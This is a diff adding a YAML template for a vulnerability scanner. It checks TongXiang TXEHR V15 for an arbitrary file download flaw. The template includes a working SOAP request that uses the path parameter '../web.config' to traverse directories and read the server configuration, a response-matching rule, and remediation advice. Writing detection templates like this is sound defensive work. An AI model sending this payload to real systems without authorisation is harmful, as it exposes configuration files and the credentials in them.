@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-tongxiang-downloadtemplate-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Service/DownloadTemplate.asmx
+    Headers: 'Content-Type: text/xml;charset=UTF-8'
+    PostData: '<?xml version="1.0" encoding="utf-8"?><soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:tem="http://tempuri.org/"><soapenv:Header/><soapenv:Body><tem:DownloadFile><tem:path>../web.config</tem:path></tem:DownloadFile></soapenv:Body></soapenv:Envelope>'
+    AdditionalParams: ''
+    Remark: SOAP DownloadFile 的 path 参数穿越读取 web.config 验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: '<configuration'
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 同享TXEHR
+Lang: []
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 同享 TXEHR V15 人力管理平台 DownloadTemplate.asmx 任意文件下载
+    Description: |
+      同享 TXEHR V15 人力管理管理平台 /Service/DownloadTemplate.asmx 的 DownloadFile 方法
+      path 参数未做路径校验，可穿越下载 web.config 等任意文件。
+      判定依据（文件内容回显）：读取 ../web.config，只有响应包含 <configuration 节点特征
+      才判定漏洞，误报率低。
+      已知边界：仅适用 .NET 部署。
+    Solution: |
+      对 path 参数做白名单校验；SOAP 服务接口加鉴权。
+  en:
+    Name: TongXiang TXEHR V15 DownloadTemplate.asmx Arbitrary File Download
+    Description: |
+      The DownloadFile method of TongXiang TXEHR V15 /Service/DownloadTemplate.asmx accepts an
+      unvalidated path parameter, allowing traversal downloads of web.config and other files.
+      Detection (file content echo): reads ../web.config and requires the <configuration element in
+      the response.
+      Known limits: .NET deployments only.
+    Solution: |
+      Whitelist the path parameter; authenticate the SOAP service.
